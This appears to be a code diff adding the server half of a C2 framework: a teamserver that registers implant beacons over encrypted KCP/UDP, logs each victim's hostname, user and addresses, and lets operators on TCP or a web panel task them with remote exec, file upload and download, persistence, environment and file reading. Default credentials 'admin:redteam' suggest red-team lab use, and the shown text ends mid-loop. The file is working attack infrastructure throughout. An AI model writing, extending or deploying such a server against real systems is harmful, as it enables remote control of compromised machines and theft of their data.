@@ -1,0 +1,1021 @@
+// Multi-player C2 teamserver: KCP/UDP beacon listener + line protocol TCP operator server.
+namespace c2.server
+
+struct Config {
+    udp_port: u16,
+    tcp_port: u16,
+    psk: str,
+    users_path: str,
+}
+
+struct OpConn {
+    fd: i32,
+    inbox: std.bytes.Bytes,
+    outbox: std.bytes.Bytes,
+    authed: bool,
+    user: str,
+    closing: bool,
+}
+
+struct HttpConn {
+    fd: i32,
+    inbox: std.bytes.Bytes,
+    outbox: std.bytes.Bytes,
+    processed: bool,
+    closing: bool,
+}
+
+struct BeaconRec {
+    id: u64,
+    session_id: u64,
+    registered: bool,
+    hostname: str,
+    username: str,
+    os: str,
+    arch: str,
+    pid: u32,
+    ips: str,
+    info: str,
+    addr: str,
+    kcp: c2.kcp.Kcp,
+    last_seen: u32,
+    first_seen: u32,
+    sleep_ms: u32,
+    jitter: u8,
+    online: bool,
+    pending: Vec<u64>,
+}
+
+struct TaskRec {
+    id: u64,
+    beacon_id: u64,
+    op: u8,
+    arg1: Vec<u8>,
+    arg2: Vec<u8>,
+    state: u8,
+    status: u8,
+    output: Vec<u8>,
+    operator: str,
+    created_ms: u32,
+    done_ms: u32,
+}
+
+fn parse_u64_or(s: str, fallback: u64) -> u64 {
+    let v = std.num.parse_u64(s) catch { _ => { return fallback } }
+    v
+}
+
+fn arg_value(args: Vec<str>, name: str, fallback: str) -> str {
+    for i in 0..args.len() {
+        if args[i] == name && i + 1 < args.len() {
+            return args[i + 1].clone()
+        }
+    }
+    fallback.clone()
+}
+
+fn load_users(path: str) -> Vec<(str, str)> needs { std.sys.Fs } {
+    let out = Vec.new<(str, str)>()
+    let txt: Option<str> = try { .Some(std.sys.Fs.read_text(path)?) } catch { _ => .None }
+    match txt {
+        .Some(t) => {
+            for line in t.lines() {
+                let l = line.trim()
+                if l.len() > 0 && !l.starts_with("#") {
+                    let pair: Option<std.text.Pair> = try { .Some(l.split_once(":")?) } catch { _ => .None }
+                    if pair is .Some(p) {
+                        out.push((p.before.clone(), p.after.clone()))
+                    }
+                }
+            }
+        },
+        .None => { },
+    }
+    if out.len() == 0 {
+        out.push(("admin".clone(), "redteam".clone()))
+    }
+    out
+}
+
+fn check_user(users: Vec<(str, str)>, user: str, pass: str) -> bool {
+    for u in users {
+        if u.0 == user && u.1 == pass {
+            return true
+        }
+    }
+    false
+}
+
+fn op_from_name(s: str) -> u8 {
+    match s {
+        "exec" => c2.msg.OP_EXEC,
+        "ls" => c2.msg.OP_LS,
+        "download" => c2.msg.OP_DOWNLOAD,
+        "upload" => c2.msg.OP_UPLOAD,
+        "sysinfo" => c2.msg.OP_SYSINFO,
+        "ps" => c2.msg.OP_PS,
+        "netstat" => c2.msg.OP_NETSTAT,
+        "sleep" => c2.msg.OP_SLEEP,
+        "exit" => c2.msg.OP_EXIT,
+        "persist" => c2.msg.OP_PERSIST,
+        "cat" => c2.msg.OP_CAT,
+        "env" => c2.msg.OP_ENV,
+        _ => parse_u64_or(s, 0u64).to_u8(),
+    }
+}
+
+fn b64enc(data: [u8]) -> str {
+    std.enc.base64_str(data, std.enc.Base64.Standard)
+}
+
+fn b64dec(s: str) -> Vec<u8> {
+    if s.len() == 0 || s == "-" {
+        return Vec.new<u8>()
+    }
+    let bs = std.bytes.of_str(s)
+    std.enc.base64_decode_vec(bs.view_of(), std.enc.Base64.Standard) catch { _ => Vec.new<u8>() }
+}
+
+// ---- raw fd helpers ----
+
+enum Step { Moved { n: u64 }, Blocked, Ended, Failed }
+
+fn step_of(err: std.sys.IoError) -> Step {
+    match err.kind {
+        .WouldBlock => .Blocked,
+        .Other(code) => if code == std.os.EINTR { .Blocked } else { .Failed },
+        _ => .Failed,
+    }
+}
+
+fn udp_recv(raw: i32, mut buf: std.bytes.Bytes, max: u64) -> Option<std.sys.DatagramInfo> needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let res: Option<std.sys.DatagramInfo> = try {
+        .Some(std.sys.Net.recv_from(fd, mut buf, max)?)
+    } catch {
+        _ => .None,
+    }
+    let _ = std.os.into_raw(move fd)
+    res
+}
+
+fn udp_send(raw: i32, addr: std.sys.SocketAddr, data: [u8]) -> u64 needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let n: u64 = try {
+        std.sys.Net.send_to(fd, addr, data)?
+    } catch {
+        _ => 0u64,
+    }
+    let _ = std.os.into_raw(move fd)
+    n
+}
+
+fn tcp_accept(listener_raw: i32) -> Option<i32> needs { std.sys.Net } {
+    let lfd = std.os.from_raw(listener_raw)
+    let res: Option<std.os.Fd> = try {
+        .Some(std.sys.Net.accept_nonblocking(lfd)?)
+    } catch {
+        _ => .None,
+    }
+    let _ = std.os.into_raw(move lfd)
+    match res {
+        .Some(newfd) => {
+            let _ = std.sys.Net.set_nonblocking(newfd, true) catch { _ => () }
+            let raw = std.os.into_raw(move newfd)
+            .Some(raw)
+        },
+        .None => .None,
+    }
+}
+
+fn tcp_read_some(raw: i32, mut into: std.bytes.Bytes) -> Step needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let st: Step = try {
+        let n = std.sys.Net.recv_upto(fd, mut into, 4096)?
+        if n == 0 { .Ended } else { .Moved { n } }
+    } catch { err => step_of(err) }
+    let _ = std.os.into_raw(move fd)
+    st
+}
+
+fn tcp_write_some(raw: i32, tx: std.bytes.Bytes, from: u64) -> Step needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let st: Step = try {
+        .Moved { n: std.sys.Net.send_from(fd, tx, from)? }
+    } catch { err => step_of(err) }
+    let _ = std.os.into_raw(move fd)
+    st
+}
+
+fn close_raw(raw: i32) needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    std.sys.Net.close_quiet(move fd)
+}
+
+fn set_nonblock_raw(raw: i32) needs { std.sys.Net } {
+    let fd = std.os.from_raw(raw)
+    let _ = std.sys.Net.set_nonblocking(fd, true) catch { _ => () }
+    let _ = std.os.into_raw(move fd)
+}
+
+fn flush_conn(mut c: OpConn) -> bool needs { std.sys.Net } {
+    let sent: Step = loop (at: u64 = 0) {
+        if at == c.outbox.len() { break .Moved { n: at } }
+        match tcp_write_some(c.fd, c.outbox, at) {
+            .Moved { n } => continue(at + n),
+            .Blocked => break .Moved { n: at },
+            _ => break .Failed,
+        }
+    }
+    match sent {
+        .Moved { n } => {
+            c.outbox.consume(n)
+            true
+        },
+        _ => false,
+    }
+}
+
+// ---- events / clients ----
+
+fn add_event(mut events: Vec<str>, text: str) {
+    events.push(text.clone())
+    if events.len() > 200 {
+        let _old: Option<str> = try { .Some(events.remove(0)?) } catch { _ => .None }
+    }
+}
+
+fn broadcast(mut clients: Vec<OpConn>, text: str) {
+    for c in mut clients {
+        if c.authed && !c.closing {
+            c.outbox.push_str("EVENT ")
+            c.outbox.push_str(text)
+            c.outbox.push_byte('\n')
+        }
+    }
+}
+
+fn emit_event(mut events: Vec<str>, mut clients: Vec<OpConn>, text: str) {
+    add_event(mut events, text.clone())
+    broadcast(mut clients, text)
+}
+
+fn reply(mut clients: Vec<OpConn>, ci: u64, text: str) {
+    clients[ci].outbox.push_str(text)
+    clients[ci].outbox.push_byte('\n')
+}
+
+// ---- beacon handling ----
+
+fn find_beacon_by_sid(beacons: Vec<BeaconRec>, sid: u64) -> Option<u64> {
+    for i in 0..beacons.len() {
+        if beacons[i].session_id == sid { return .Some(i) }
+    }
+    .None
+}
+
+fn flush_tasks(mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, idx: u64) {
+    if !beacons[idx].registered { return }
+    let pend = Vec.new<u64>()
+    for tid in beacons[idx].pending { pend.push(tid) }
+    beacons[idx].pending.clear()
+    for tid in pend {
+        let ti_opt: Option<u64> = .None
+        for i in 0..tasks.len() {
+            if tasks[i].id == tid { ti_opt = .Some(i) }
+        }
+        if ti_opt is .Some(ti) {
+            if tasks[ti].state == 0 {
+                let tmsg = c2.msg.TaskMsg {
+                    task_id: tid,
+                    op: tasks[ti].op,
+                    arg1: tasks[ti].arg1.clone(),
+                    arg2: tasks[ti].arg2.clone(),
+                }
+                if c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_task(tmsg)) {
+                    tasks[ti].state = 1
+                } else {
+                    beacons[idx].pending.push(tid)
+                }
+            }
+        }
+    }
+}
+
+fn handle_packet(mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut clients: Vec<OpConn>, mut events: Vec<str>, psk: str, packet: [u8], src: str, now: u32) {
+    let opened = c2.wire.unpack(psk, packet)
+    match opened {
+        .Some(p) => {
+            let sid = p.0
+            let plain = p.1
+            let idx_opt = find_beacon_by_sid(beacons, sid)
+            let idx: u64 = match idx_opt {
+                .Some(i) => i,
+                .None => {
+                    let rec = BeaconRec {
+                        id: 0,
+                        session_id: sid,
+                        registered: false,
+                        hostname: "",
+                        username: "",
+                        os: "",
+                        arch: "",
+                        pid: 0,
+                        ips: "",
+                        info: "",
+                        addr: src.clone(),
+                        kcp: c2.kcp.Kcp.new((sid & 0xFFFF_FFFFu64).to_u32()),
+                        last_seen: now,
+                        first_seen: now,
+                        sleep_ms: 5000,
+                        jitter: 20,
+                        online: true,
+                        pending: Vec.new<u64>(),
+                    }
+                    beacons.push(rec)
+                    beacons.len() - 1
+                },
+            }
+            beacons[idx].addr = src.clone()
+            beacons[idx].last_seen = now
+            c2.kcp.input(mut beacons[idx].kcp, plain.view_of(), now)
+            loop {
+                let mb_opt = c2.kcp.recv(mut beacons[idx].kcp)
+                match mb_opt {
+                    .Some(mb) => {
+                        let msg_opt = c2.msg.decode(move mb)
+                        match msg_opt {
+                            .Some(m) => match m {
+                                c2.msg.Message.Hello(h) => {
+                                    let old_opt: Option<u64> = .None
+                                    for i in 0..beacons.len() {
+                                        if i != idx && beacons[i].registered && beacons[i].id == h.beacon_id {
+                                            old_opt = .Some(i)
+                                        }
+                                    }
+                                    if old_opt is .Some(oi) {
+                                        let old_pend = beacons[oi].pending.clone()
+                                        for tid in old_pend { beacons[idx].pending.push(tid) }
+                                        let _removed: Option<BeaconRec> = try { .Some(beacons.remove(oi)?) } catch { _ => .None }
+                                        if oi < idx { idx -= 1 }
+                                    }
+                                    beacons[idx].id = h.beacon_id
+                                    beacons[idx].registered = true
+                                    beacons[idx].hostname = h.hostname.clone()
+                                    beacons[idx].username = h.username.clone()
+                                    beacons[idx].os = h.os.clone()
+                                    beacons[idx].arch = h.arch.clone()
+                                    beacons[idx].pid = h.pid
+                                    beacons[idx].ips = h.ips.clone()
+                                    beacons[idx].info = h.info.clone()
+                                    beacons[idx].sleep_ms = h.sleep_ms
+                                    beacons[idx].jitter = h.jitter
+                                    beacons[idx].online = true
+                                    beacons[idx].last_seen = now
+                                    let ack = c2.msg.HelloAck { beacon_id: h.beacon_id, sleep_ms: h.sleep_ms, jitter: h.jitter }
+                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_hello_ack(ack))
+                                    let ev = "checkin ${h.beacon_id} ${h.hostname} ${h.username} ${h.os} ${h.arch} ${beacons[idx].addr}"
+                                    emit_event(mut events, mut clients, ev)
+                                },
+                                c2.msg.Message.Poll(bid) => {
+                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
+                                },
+                                c2.msg.Message.Result(r) => {
+                                    for i in 0..tasks.len() {
+                                        if tasks[i].id == r.task_id {
+                                            tasks[i].state = 2
+                                            tasks[i].status = r.status
+                                            tasks[i].output = r.output.clone()
+                                            tasks[i].done_ms = now
+                                            let ev = "result ${r.task_id} ${tasks[i].beacon_id} ${c2.msg.op_name(tasks[i].op)} ${r.status} ${r.output.len()}"
+                                            emit_event(mut events, mut clients, ev)
+                                        }
+                                    }
+                                },
+                                c2.msg.Message.Ping(bid) => {
+                                    let _ = c2.kcp.send(mut beacons[idx].kcp, c2.msg.encode_pong(bid))
+                                },
+                                _ => { },
+                            },
+                            .None => { },
+                        }
+                    },
+                    .None => break,
+                }
+            }
+            flush_tasks(mut beacons, mut tasks, idx)
+        },
+        .None => { },
+    }
+}
+
+// ---- operator commands ----
+
+fn handle_line(mut clients: Vec<OpConn>, ci: u64, line: str, users: Vec<(str, str)>, mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut events: Vec<str>, next_task_id: u64, now: u32) -> u64 {
+    let nid = next_task_id
+    let parts = line.trim().split(" ")
+    if parts.len() == 0 { return nid }
+    let cmd = parts[0].clone()
+    if !clients[ci].authed {
+        if cmd == "AUTH" && parts.len() >= 3 {
+            if check_user(users, parts[1], parts[2]) {
+                clients[ci].authed = true
+                clients[ci].user = parts[1].clone()
+                let r = "OK ${parts[1]}"
+                reply(mut clients, ci, r)
+                let ev = "operator ${parts[1]} joined"
+                emit_event(mut events, mut clients, ev)
+            } else {
+                reply(mut clients, ci, "ERR auth")
+            }
+        } else {
+            reply(mut clients, ci, "ERR auth_required")
+        }
+        return nid
+    }
+    if cmd == "PING" {
+        reply(mut clients, ci, "PONG")
+    } else if cmd == "LIST" {
+        let count: u64 = 0
+        for b in beacons {
+            if b.registered { count += 1 }
+        }
+        reply(mut clients, ci, "BEACONS $count")
+        for b in beacons {
+            if b.registered {
+                let online: u64 = if b.online { 1u64 } else { 0u64 }
+                let age = now.to_u64() - b.last_seen.to_u64()
+                let line = "B|${b.id}|$online|${b.hostname}|${b.username}|${b.os}|${b.arch}|${b.addr}|${b.sleep_ms}|${b.jitter}|$age|${b.pending.len()}"
+                reply(mut clients, ci, line)
+            }
+        }
+        reply(mut clients, ci, "END")
+    } else if cmd == "TASK" && parts.len() >= 3 {
+        let bid = parse_u64_or(parts[1], 0u64)
+        let op = op_from_name(parts[2])
+        let a1s = if parts.len() > 3 { parts[3].clone() } else { "-".clone() }
+        let a2s = if parts.len() > 4 { parts[4].clone() } else { "-".clone() }
+        let bi_opt: Option<u64> = .None
+        for i in 0..beacons.len() {
+            if beacons[i].registered && beacons[i].id == bid { bi_opt = .Some(i) }
+        }
+        if bi_opt is .Some(bi) {
+            let tid = nid
+            nid += 1
+            let tr = TaskRec {
+                id: tid,
+                beacon_id: bid,
+                op,
+                arg1: b64dec(a1s),
+                arg2: b64dec(a2s),
+                state: 0,
+                status: 0,
+                output: Vec.new<u8>(),
+                operator: clients[ci].user.clone(),
+                created_ms: now,
+                done_ms: 0,
+            }
+            tasks.push(tr)
+            beacons[bi].pending.push(tid)
+            reply(mut clients, ci, "TASK $tid")
+            let ev = "task $tid $bid ${c2.msg.op_name(op)} by ${clients[ci].user}"
+            emit_event(mut events, mut clients, ev)
+            // try to deliver immediately
+            flush_tasks(mut beacons, mut tasks, bi)
+        } else {
+            reply(mut clients, ci, "ERR no_beacon")
+        }
+    } else if cmd == "RESULT" && parts.len() >= 2 {
+        let tid = parse_u64_or(parts[1], 0u64)
+        let ti_opt: Option<u64> = .None
+        for i in 0..tasks.len() {
+            if tasks[i].id == tid { ti_opt = .Some(i) }
+        }
+        if ti_opt is .Some(ti) {
+            let enc = b64enc(tasks[ti].output.view_of())
+            let r = "RESULT ${tasks[ti].id} ${tasks[ti].state} ${tasks[ti].status} $enc"
+            reply(mut clients, ci, r)
+        } else {
+            reply(mut clients, ci, "ERR no_task")
+        }
+    } else if cmd == "TASKS" && parts.len() >= 2 {
+        let bid = parse_u64_or(parts[1], 0u64)
+        let cnt = tasks.len()
+        reply(mut clients, ci, "TASKS $cnt")
+        for t in tasks {
+            if t.beacon_id == bid {
+                let line = "T|${t.id}|${c2.msg.op_name(t.op)}|${t.state}|${t.status}|${t.operator}|${t.created_ms}|${t.done_ms}|${t.output.len()}"
+                reply(mut clients, ci, line)
+            }
+        }
+        reply(mut clients, ci, "END")
+    } else if cmd == "EVENTS" {
+        let n = events.len()
+        reply(mut clients, ci, "EVENTS $n")
+        for e in events {
+            reply(mut clients, ci, "E|$e")
+        }
+        reply(mut clients, ci, "END")
+    } else if cmd == "WHOAMI" {
+        reply(mut clients, ci, "USER ${clients[ci].user}")
+    } else if cmd == "QUIT" {
+        reply(mut clients, ci, "BYE")
+        clients[ci].closing = true
+    } else {
+        reply(mut clients, ci, "ERR unknown")
+    }
+    nid
+}
+
+fn read_client(mut clients: Vec<OpConn>, ci: u64, users: Vec<(str, str)>, mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut events: Vec<str>, next_task_id: u64, now: u32) -> u64 needs { std.sys.Net } {
+    let nid = next_task_id
+    let st = tcp_read_some(clients[ci].fd, mut clients[ci].inbox)
+    match st {
+        .Ended => {
+            clients[ci].closing = true
+            return nid
+        },
+        .Failed => {
+            clients[ci].closing = true
+            return nid
+        },
+        .Blocked => { return nid },
+        .Moved { n } => { let _ = n },
+    }
+    let n = clients[ci].inbox.len()
+    let at: u64 = 0
+    while at < n {
+        let nl = std.bytes.find_byte(clients[ci].inbox, at, n, '\n')
+        if nl == n { break }
+        let span = std.bytes.Span { off: at.to_u32(), len: (nl - at).to_u32() }
+        let line = try { std.bytes.to_str(clients[ci].inbox.view_span(span))?.trim_end() } catch { _ => "" }
+        if line.len() > 0 {
+            nid = handle_line(mut clients, ci, line, users, mut beacons, mut tasks, mut events, nid, now)
+        }
+        at = nl + 1
+    }
+    clients[ci].inbox.consume(at)
+    nid
+}
+
+// ---- web UI HTTP handling ----
+
+fn make_token() -> str needs { std.sys.Random } fails { std.os.Errno } {
+    let r = std.sys.Random.bytes(16)?
+    std.enc.hex_str(r.view_of())
+}
+
+fn auth_token(tokens: Vec<(str, str)>, token: str) -> Option<str> {
+    for t in tokens {
+        if t.0 == token { return .Some(t.1.clone()) }
+    }
+    .None
+}
+
+fn remove_token(mut tokens: Vec<(str, str)>, token: str) {
+    let i: u64 = 0
+    while i < tokens.len() {
+        if tokens[i].0 == token {
+            let _r: Option<(str, str)> = try { .Some(tokens.remove(i)?) } catch { _ => .None }
+        } else {
+            i += 1
+        }
+    }
+}
+
+fn flush_http(mut h: HttpConn) -> bool needs { std.sys.Net } {
+    let sent: Step = loop (at: u64 = 0) {
+        if at == h.outbox.len() { break .Moved { n: at } }
+        match tcp_write_some(h.fd, h.outbox, at) {
+            .Moved { n } => continue(at + n),
+            .Blocked => break .Moved { n: at },
+            _ => break .Failed,
+        }
+    }
+    match sent {
+        .Moved { n } => {
+            h.outbox.consume(n)
+            true
+        },
+        _ => false,
+    }
+}
+
+fn handle_http(method: str, path: str, query: str, body: Vec<u8>, users: Vec<(str, str)>, mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut events: Vec<str>, mut clients: Vec<OpConn>, mut tokens: Vec<(str, str)>, next_task_id: u64, now: u32, index_html: str) -> (Vec<u8>, u64) needs { std.sys.Random } {
+    let nid = next_task_id
+    if method == "GET" && (path == "/" || path == "/index.html") {
+        return (c2.web.response(200, "text/html; charset=utf-8", std.bytes.of_str(index_html)), nid)
+    }
+    if method == "POST" && path == "/api/login" {
+        let body_s = body.to_str() catch { _ => "" }
+        let req_opt: Option<c2.web.LoginBody> = try { .Some(std.json.decode<c2.web.LoginBody>(body_s)?) } catch { _ => .None }
+        match req_opt {
+            .Some(l) => {
+                if check_user(users, l.user, l.pass) {
+                    let tok_opt: Option<str> = try { .Some(make_token()?) } catch { _ => .None }
+                    match tok_opt {
+                        .Some(tok) => {
+                            tokens.push((tok.clone(), l.user.clone()))
+                            let ev = "operator ${l.user} joined (web)"
+                            emit_event(mut events, mut clients, ev)
+                            let j = "{\"ok\":true,\"token\":\"$tok\",\"user\":${c2.web.json_str(l.user)}}"
+                            return (c2.web.json_response(200, j), nid)
+                        },
+                        .None => return (c2.web.json_response(500, "{\"error\":\"token_failed\"}"), nid),
+                    }
+                } else {
+                    return (c2.web.json_response(401, "{\"error\":\"bad_credentials\"}"), nid)
+                }
+            },
+            .None => return (c2.web.json_response(400, "{\"error\":\"bad_json\"}"), nid),
+        }
+    }
+    if method == "GET" && path == "/api/beacons" {
+        let tok = c2.web.query_param(query, "token")
+        match tok {
+            .Some(t) => {
+                match auth_token(tokens, t) {
+                    .Some(_u) => {
+                        let j = std.bytes.Bytes.with_capacity(4096)
+                        j.push_str("{\"beacons\":[")
+                        let first = true
+                        for b in beacons {
+                            if b.registered {
+                                if !first { j.push_byte(',') }
+                                first = false
+                                let online = if b.online { "true" } else { "false" }
+                                let age = now.to_u64() - b.last_seen.to_u64()
+                                j.push_str("{\"id\":\"${b.id}\",\"online\":$online,\"hostname\":${c2.web.json_str(b.hostname)},\"username\":${c2.web.json_str(b.username)},\"os\":${c2.web.json_str(b.os)},\"arch\":${c2.web.json_str(b.arch)},\"addr\":${c2.web.json_str(b.addr)},\"sleep_ms\":${b.sleep_ms},\"jitter\":${b.jitter},\"pending\":${b.pending.len()},\"age_ms\":$age}")
+                            }
+                        }
+                        j.push_str("]}")
+                        let js = j.to_str() catch { _ => "{}" }
+                        return (c2.web.json_response(200, js), nid)
+                    },
+                    .None => return (c2.web.unauthorized(), nid),
+                }
+            },
+            .None => return (c2.web.unauthorized(), nid),
+        }
+    }
+    if method == "POST" && path == "/api/task" {
+        let body_s = body.to_str() catch { _ => "" }
+        let req_opt: Option<c2.web.TaskBody> = try { .Some(std.json.decode<c2.web.TaskBody>(body_s)?) } catch { _ => .None }
+        match req_opt {
+            .Some(tb) => {
+                match auth_token(tokens, tb.token) {
+                    .Some(opuser) => {
+                        let bid = parse_u64_or(tb.beacon, 0u64)
+                        let op = op_from_name(tb.op)
+                        let a1 = b64dec(tb.arg1)
+                        let a2 = b64dec(tb.arg2)
+                        let bi_opt: Option<u64> = .None
+                        for i in 0..beacons.len() {
+                            if beacons[i].registered && beacons[i].id == bid { bi_opt = .Some(i) }
+                        }
+                        match bi_opt {
+                            .Some(bi) => {
+                                let tid = nid
+                                nid += 1
+                                let tr = TaskRec {
+                                    id: tid,
+                                    beacon_id: bid,
+                                    op,
+                                    arg1: a1,
+                                    arg2: a2,
+                                    state: 0,
+                                    status: 0,
+                                    output: Vec.new<u8>(),
+                                    operator: opuser.clone(),
+                                    created_ms: now,
+                                    done_ms: 0,
+                                }
+                                tasks.push(tr)
+                                beacons[bi].pending.push(tid)
+                                let ev = "task $tid $bid ${c2.msg.op_name(op)} by $opuser (web)"
+                                emit_event(mut events, mut clients, ev)
+                                flush_tasks(mut beacons, mut tasks, bi)
+                                return (c2.web.json_response(200, "{\"task_id\":\"$tid\"}"), nid)
+                            },
+                            .None => return (c2.web.json_response(404, "{\"error\":\"no_beacon\"}"), nid),
+                        }
+                    },
+                    .None => return (c2.web.unauthorized(), nid),
+                }
+            },
+            .None => return (c2.web.json_response(400, "{\"error\":\"bad_json\"}"), nid),
+        }
+    }
+    if method == "GET" && path == "/api/result" {
+        let tok = c2.web.query_param(query, "token")
+        let idq = c2.web.query_param(query, "id")
+        match (tok, idq) {
+            (.Some(t), .Some(ids)) => {
+                match auth_token(tokens, t) {
+                    .Some(_u) => {
+                        let tid = parse_u64_or(ids, 0u64)
+                        let ti_opt: Option<u64> = .None
+                        for i in 0..tasks.len() {
+                            if tasks[i].id == tid { ti_opt = .Some(i) }
+                        }
+                        match ti_opt {
+                            .Some(ti) => {
+                                let enc = b64enc(tasks[ti].output.view_of())
+                                let j = "{\"id\":\"${tasks[ti].id}\",\"state\":${tasks[ti].state},\"status\":${tasks[ti].status},\"output_b64\":\"$enc\"}"
+                                return (c2.web.json_response(200, j), nid)
+                            },
+                            .None => return (c2.web.json_response(404, "{\"error\":\"no_task\"}"), nid),
+                        }
+                    },
+                    .None => return (c2.web.unauthorized(), nid),
+                }
+            },
+            _ => return (c2.web.json_response(400, "{\"error\":\"missing_params\"}"), nid),
+        }
+    }
+    if method == "GET" && path == "/api/tasks" {
+        let tok = c2.web.query_param(query, "token")
+        let bq = c2.web.query_param(query, "beacon")
+        match (tok, bq) {
+            (.Some(t), .Some(bids)) => {
+                match auth_token(tokens, t) {
+                    .Some(_u) => {
+                        let bid = parse_u64_or(bids, 0u64)
+                        let j = std.bytes.Bytes.with_capacity(2048)
+                        j.push_str("{\"tasks\":[")
+                        let first = true
+                        for x in tasks {
+                            if x.beacon_id == bid {
+                                if !first { j.push_byte(',') }
+                                first = false
+                                j.push_str("{\"id\":\"${x.id}\",\"op\":${c2.web.json_str(c2.msg.op_name(x.op))},\"state\":${x.state},\"status\":${x.status},\"operator\":${c2.web.json_str(x.operator)},\"output_len\":${x.output.len()}}")
+                            }
+                        }
+                        j.push_str("]}")
+                        let js = j.to_str() catch { _ => "{}" }
+                        return (c2.web.json_response(200, js), nid)
+                    },
+                    .None => return (c2.web.unauthorized(), nid),
+                }
+            },
+            _ => return (c2.web.json_response(400, "{\"error\":\"missing_params\"}"), nid),
+        }
+    }
+    if method == "GET" && path == "/api/events" {
+        let tok = c2.web.query_param(query, "token")
+        match tok {
+            .Some(t) => {
+                match auth_token(tokens, t) {
+                    .Some(_u) => {
+                        let j = std.bytes.Bytes.with_capacity(4096)
+                        j.push_str("{\"events\":[")
+                        let first = true
+                        let start = if events.len() > 120 { events.len() - 120 } else { 0 }
+                        for i in start..events.len() {
+                            if !first { j.push_byte(',') }
+                            first = false
+                            j.push_str(c2.web.json_str(events[i]))
+                        }
+                        j.push_str("]}")
+                        let js = j.to_str() catch { _ => "{}" }
+                        return (c2.web.json_response(200, js), nid)
+                    },
+                    .None => return (c2.web.unauthorized(), nid),
+                }
+            },
+            .None => return (c2.web.unauthorized(), nid),
+        }
+    }
+    if method == "POST" && path == "/api/logout" {
+        let tok = c2.web.query_param(query, "token")
+        match tok {
+            .Some(t) => {
+                remove_token(mut tokens, t)
+                return (c2.web.json_response(200, "{\"ok\":true}"), nid)
+            },
+            .None => return (c2.web.json_response(200, "{\"ok\":true}"), nid),
+        }
+    }
+    (c2.web.json_response(404, "{\"error\":\"not_found\"}"), nid)
+}
+
+fn read_http(mut hcons: Vec<HttpConn>, hi: u64, users: Vec<(str, str)>, mut beacons: Vec<BeaconRec>, mut tasks: Vec<TaskRec>, mut events: Vec<str>, mut clients: Vec<OpConn>, mut tokens: Vec<(str, str)>, next_task_id: u64, now: u32, index_html: str) -> u64 needs { std.sys.Net, std.sys.Random } {
+    let nid = next_task_id
+    let st = tcp_read_some(hcons[hi].fd, mut hcons[hi].inbox)
+    match st {
+        .Ended => { hcons[hi].closing = true; return nid },
+        .Failed => { hcons[hi].closing = true; return nid },
+        .Blocked => { return nid },
+        .Moved { n } => { let _ = n },
+    }
+    if !hcons[hi].processed {
+        let complete = c2.web.request_complete(hcons[hi].inbox.view_of())
+        if complete {
+            let req_opt = c2.web.parse_request(hcons[hi].inbox.view_of())
+            let resp: Vec<u8> = match req_opt {
+                .Some(req) => {
+                    let (r, nid2) = handle_http(req.method, req.path, req.query, req.body, users, mut beacons, mut tasks, mut events, mut clients, mut tokens, nid, now, index_html)
+                    nid = nid2
+                    r
+                },
+                .None => c2.web.response(400, "application/json", std.bytes.of_str("{\"error\":\"bad_request\"}")),
+            }
+            hcons[hi].outbox.push_bytes(resp.view_of())
+            hcons[hi].processed = true
+        }
+    }
+    nid
+}
+
+pub fn main() fails { std.sys.IoError, std.Malformed, std.os.Errno } {
+    provide { std.sys.Host } {
+        let args = std.os.args()
+        let udp_port = parse_u64_or(arg_value(args, "--udp", "4000"), 4000u64).to_u16()
+        let tcp_port = parse_u64_or(arg_value(args, "--tcp", "4001"), 4001u64).to_u16()
+        let web_port = parse_u64_or(arg_value(args, "--web", "8080"), 8080u64).to_u16()
+        let psk = arg_value(args, "--psk", "blood-c2-lab-psk-2026")
+        let users_path = arg_value(args, "--users", "ops.txt")
+        let users = load_users(users_path)
+        let index_html = std.sys.Fs.read_text("web/index.html") catch { _ => "<h1>SLOP C2</h1><p>web/index.html not found</p>" }
+
+        let udp_addr = std.sys.SocketAddr.parse("0.0.0.0:$udp_port")?
+        let udp_fd = std.sys.bind_udp(udp_addr)?
+        let udp_raw = std.os.into_raw(move udp_fd)
+        set_nonblock_raw(udp_raw)
+
+        let tcp_addr = std.sys.SocketAddr.parse("0.0.0.0:$tcp_port")?
+        let listen_fd = std.sys.Net.listen(tcp_addr, std.sys.ListenOptions { reuse_addr: true, reuse_port: false, backlog: 128, v6_only: .None })?
+        let listen_raw = std.os.into_raw(move listen_fd)
+        set_nonblock_raw(listen_raw)
+
+        let web_addr = std.sys.SocketAddr.parse("0.0.0.0:$web_port")?
+        let web_listen_fd = std.sys.Net.listen(web_addr, std.sys.ListenOptions { reuse_addr: true, reuse_port: false, backlog: 128, v6_only: .None })?
+        let web_listen_raw = std.os.into_raw(move web_listen_fd)
+        set_nonblock_raw(web_listen_raw)
+
+        let poll = std.sys.Poll.open()?
+        std.sys.Poll.register(mut poll, udp_raw, std.sys.Token { raw: 1 }, std.sys.Interest.of(.Readable))?
+        std.sys.Poll.register(mut poll, listen_raw, std.sys.Token { raw: 2 }, std.sys.Interest.of(.Readable))?
+        std.sys.Poll.register(mut poll, web_listen_raw, std.sys.Token { raw: 3 }, std.sys.Interest.of(.Readable))?
+
+        let clients = Vec.new<OpConn>()
+        let http_conns = Vec.new<HttpConn>()
+        let tokens = Vec.new<(str, str)>()
+        let beacons = Vec.new<BeaconRec>()
+        let tasks = Vec.new<TaskRec>()
+        let events = Vec.new<str>()
+        let next_task_id: u64 = 1
+        let rx = std.bytes.Bytes.with_capacity(4096)
+        let pe = Vec.new<std.sys.PollEvent>()
+
+        std.sys.Stdio.write_out("c2 teamserver listening udp/$udp_port (kcp) tcp/$tcp_port (operators) web/$web_port (ui)\n")?
+
+        loop {
+            pe.clear()
+            let _ = std.sys.Poll.wait(mut poll, mut pe, .Some(10_000_000u64))?
+            let now = c2.kcp.now_ms()
+            for ev in pe {
+                let tok = ev.token.raw
+                if tok == 1 {
+                    loop {
+                        rx.clear()
